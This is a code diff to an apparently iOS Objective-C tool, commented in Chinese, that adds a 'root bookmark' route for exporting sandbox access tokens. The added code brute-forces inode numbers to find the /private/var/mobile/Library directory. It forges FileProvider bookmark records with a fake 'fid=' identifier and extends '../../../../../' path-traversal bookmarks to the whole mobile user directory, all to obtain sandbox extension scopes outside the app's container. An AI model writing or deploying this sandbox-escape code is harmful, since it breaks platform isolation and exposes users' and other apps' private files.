@@ -740,6 +740,7 @@ static BOOL FPCarrier(NSData **outBM, NSString **outBlob, NSString **outDomain);
 static NSString *FPIDMake(NSString *blob, NSString *provider, NSString *domain, NSString *item);
 static NSData *RebuildWithKey(NSData *src, uint32_t key, NSData *newRec,
                               uint32_t newType, BOOL drop, NSString **err);
+static NSDictionary *ExportViaPhotos(NSString *path, NSMutableArray<NSString *> *fails);
 
 // —— 导出路的公共前置：连接 + lstat + 签名核对 ——
 // 返回错误字典时调用方直接透传；成功时把书签（direct 路要用）和签名状态带出。
@@ -1000,7 +1001,86 @@ static NSDictionary *ExportViaFid(NSString *path, NSMutableArray<NSString *> *fa
     return nil;
 }
 
-// —— photos 路：穿越书签（Containers/Media 相对路径）——
+// —— 踏板索引：拿资料库目录的对象号 ——
+// 照参考实现拆包口径：先 lstat 资料库目录；拿不到就用 fsgetpath 按对象号
+// 1..65536 逐个解析，比对解析出的路径（10 秒上限，防卡死）。
+static int64_t LibraryInodeProbe(void) {
+    struct stat st;
+    if (lstat("/private/var/mobile/Library", &st) == 0) return (int64_t)st.st_ino;
+    struct statfs sfs = {0};
+    if (statfs(NSTemporaryDirectory().fileSystemRepresentation, &sfs) != 0) return 0;
+    NSDate *t0 = [NSDate date];
+    char buf[1200];
+    for (int64_t ino = 1; ino <= 65536; ino++) {
+        if ((ino & 255) == 0 && -[t0 timeIntervalSinceNow] > 10.0) {
+            L(@"  踏板索引：扫描到点收工（10 秒上限）");
+            break;
+        }
+        ssize_t n = fsgetpath(buf, sizeof(buf), &sfs.f_fsid, (uint64_t)ino);
+        if (n <= 0) continue;
+        if (strcmp(buf, "/private/var/mobile/Library") == 0) return ino;
+    }
+    return 0;
+}
+
+// —— 根书签路第一步：踏板索引书签 ——
+// 照参考实现：不直接对根目录伪造对象号，而是拿「资料库目录」的对象号当
+// 踏板，伪造 LocalStorage 载体书签 fid=<资料库对象号>。成功返回结果字典，
+// 失败返回 nil 并把原因写到 *outErr。
+static NSDictionary *RootFidAttempt(NSString *path, NSString **outErr) {
+    if (outErr) *outErr = nil;
+    NSData *carrier = nil; NSString *blob = nil, *dom = nil;
+    if (!FPCarrier(&carrier, &blob, &dom)) {
+        if (outErr) *outErr = @"没有载体书签";
+        return nil;
+    }
+    int64_t libIno = LibraryInodeProbe();
+    if (libIno <= 0) {
+        if (outErr) *outErr = @"拿不到资料库对象号";
+        return nil;
+    }
+    L(@"  根书签路：资料库对象号 %lld", libIno);
+    NSString *fpid = FPIDMake(blob, @"com.apple.FileProvider.LocalStorage", @"",
+                              [NSString stringWithFormat:@"fid=%lld", libIno]);
+    if (!fpid.length) {
+        if (outErr) *outErr = @"载体成分缺失";
+        return nil;
+    }
+    NSString *er = nil;
+    NSData *forged = RebuildWithKey(carrier, 0x2070,
+                                    [fpid dataUsingEncoding:NSUTF8StringEncoding],
+                                    0x0101, NO, &er);
+    if (!forged) {
+        if (outErr) *outErr = [NSString stringWithFormat:@"伪造书签失败 %@", er ?: @"?"];
+        return nil;
+    }
+    L(@"  根书签路：踏板书签 %lu B，fid=%lld", (unsigned long)forged.length, libIno);
+    __block NSString *resolved = nil, *xerr = nil;
+    __block NSData *scope = nil;
+    ResolveOnceTimeout(forged, &resolved, &scope, &xerr, 8);
+    if (scope.length) return ExportResult(path, @"rootbm", resolved, scope);
+    if (outErr) *outErr = xerr ?: @"no reply within 8s";
+    return nil;
+}
+
+// —— 根书签路：踏板索引 + 穿越书签（只对 mobile 根有意义）——
+// 第一步踏板索引书签；没通退穿越书签（photos 路同款，根本身用纯五层穿越）。
+// 两步都只解析不消费，8 秒超时，不通返回 nil 由调用方退老路。
+static NSDictionary *ExportViaRootBookmark(NSString *path, NSMutableArray<NSString *> *fails) {
+    ReconnectIfLost();
+    NSString *aerr = nil;
+    NSDictionary *r = RootFidAttempt(path, &aerr);
+    if (r) return r;
+    L(@"  [根书签路·踏板] not reached: %@", aerr ?: @"?");
+    [fails addObject:[NSString stringWithFormat:@"根书签路·踏板 %@", aerr ?: @"?"]];
+    r = ExportViaPhotos(path, fails);
+    if (r) return r;
+    return nil;
+}
+
+// —— photos 路：穿越书签（Containers/mobile 相对路径）——
+// 照参考实现拆包口径：Containers 之下用四层穿越，mobile 之下（含根本身）
+// 用五层穿越。载体文件所在目录向上爬五级正好落在 mobile 根。
 static NSDictionary *ExportViaPhotos(NSString *path, NSMutableArray<NSString *> *fails) {
     ReconnectIfLost();
     NSData *carrier = nil; NSString *blob = nil, *dom = nil;
@@ -1011,19 +1091,19 @@ static NSDictionary *ExportViaPhotos(NSString *path, NSMutableArray<NSString *> 
     }
     NSString *canonical = NormalizedPrivatePath([path stringByStandardizingPath]);
     NSString *containersRoot = @"/private/var/mobile/Containers";
-    NSString *mediaRoot = @"/private/var/mobile/Media";
+    NSString *mobileRoot = @"/private/var/mobile";
     NSString *item = nil;
     if ([canonical hasPrefix:[containersRoot stringByAppendingString:@"/"]]) {
         item = [@"../../../../"
                 stringByAppendingString:[canonical substringFromIndex:containersRoot.length + 1]];
-    } else if ([canonical isEqualToString:mediaRoot] ||
-               [canonical hasPrefix:[mediaRoot stringByAppendingString:@"/"]]) {
-        item = @"../../../../../Media";
-        if (canonical.length > mediaRoot.length)
-            item = [item stringByAppendingString:[canonical substringFromIndex:mediaRoot.length]];
+    } else if ([canonical isEqualToString:mobileRoot]) {
+        item = @"../../../../../";
+    } else if ([canonical hasPrefix:[mobileRoot stringByAppendingString:@"/"]]) {
+        item = [@"../../../../../"
+                stringByAppendingString:[canonical substringFromIndex:mobileRoot.length + 1]];
     }
     if (!item) {
-        L(@"  photos 路：路径不在 Containers/Media 之下，跳过");
+        L(@"  photos 路：路径不在 mobile 目录之下，跳过");
         [fails addObject:@"photos 路 路径不在覆盖范围"];
         return nil;
     }
@@ -1086,7 +1166,8 @@ NSDictionary *hd_export_token(NSString *path) {
 
 NSDictionary *hd_export_token_route(NSString *path, NSString *route) {
     // 令牌助手分路用：只跑指定的一条路，前置与 hd_export_token 相同。
-    // route: @"direct"（直路）/ @"fid"（索引路）/ @"photos"（照片路）。
+    // route: @"direct"（直路）/ @"fid"（索引路）/ @"photos"（照片路）/
+    // @"rootbm"（根书签路：踏板索引 → 穿越书签）。
     // photos 路不需要目标自己的书签，跳过书签构造这一步。
     // 入口先落一行日志：闪退后重开，从落盘日志能看到卡在哪条路。
     L(@"【路线】%@ 开始（目标 %@）", route ?: @"?", path ?: @"?");
@@ -1104,6 +1185,9 @@ NSDictionary *hd_export_token_route(NSString *path, NSString *route) {
             r = ExportViaFid(path, fails);
         } else if ([route isEqualToString:@"photos"]) {
             r = ExportViaPhotos(path, fails);
+        } else if ([route isEqualToString:@"rootbm"]) {
+            // 根书签路：踏板索引书签 → 穿越书签（photos 路同款，含根本身）。
+            r = ExportViaRootBookmark(path, fails);
         } else {
             return @{ @"ok": @NO, @"stage": @"route",
                       @"error": [NSString stringWithFormat:@"未知路线 %@", route] };
